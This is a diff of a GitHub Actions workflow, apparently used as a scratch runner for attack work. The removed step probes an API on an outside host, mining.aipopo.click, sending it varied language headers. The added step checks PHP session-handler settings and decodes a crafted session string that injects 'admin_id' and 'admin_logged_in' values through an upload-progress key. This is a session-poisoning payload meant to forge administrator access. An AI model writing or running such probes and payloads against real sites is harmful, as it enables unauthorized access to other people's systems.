@@ -5,11 +5,8 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: lang2
+      - name: phpinfo
         run: |
-          python3 - <<'PY'
-          import requests
-          U='https://mining.aipopo.click/api/wallet/kline?coin=BAD'
-          for h in [{},{'X-Language':'en'},{'X-Language':'zh-CN'},{'X-Language':'ja'},{'Accept-Language':'en-US,en;q=0.9'},{'X-Locale':'en'}]:
-            r=requests.get(U,headers=h,timeout=10); print('LX',h,r.status_code,len(r.content),r.text[:250],flush=True)
-          PY
+          php -v
+          php -i | grep -E 'session.serialize_handler|session.upload_progress|session.use_strict_mode' | head -20
+          php -r 'session_start(); $s="upload_progress_x|s:1:\"1\";admin_id|i:1;admin_logged_in|b:1;junk|a:5:{}"; var_dump(session_decode($s)); var_dump($_SESSION);'
